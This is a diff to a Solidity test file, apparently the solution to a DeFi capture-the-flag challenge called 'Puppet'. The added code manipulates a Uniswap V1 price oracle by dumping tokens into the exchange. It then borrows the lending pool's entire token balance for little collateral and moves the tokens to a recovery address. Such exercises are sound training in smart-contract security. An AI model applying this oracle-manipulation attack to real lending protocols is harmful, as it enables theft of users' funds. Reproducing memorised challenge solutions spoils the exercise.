@@ -92,7 +92,11 @@ contract PuppetChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_puppet() public checkSolvedByPlayer {
-        
+        token.approve(address(uniswapV1Exchange), type(uint256).max);
+        uniswapV1Exchange.tokenToEthSwapInput(token.balanceOf(address(player)), 1, block.timestamp * 2);
+        uint256 requiredEth = lendingPool.calculateDepositRequired(token.balanceOf(address(lendingPool)));
+        lendingPool.borrow{value: requiredEth}(token.balanceOf(address(lendingPool)), player);
+        token.transfer(recovery, token.balanceOf(player));
     }
 
     // Utility function to calculate Uniswap prices
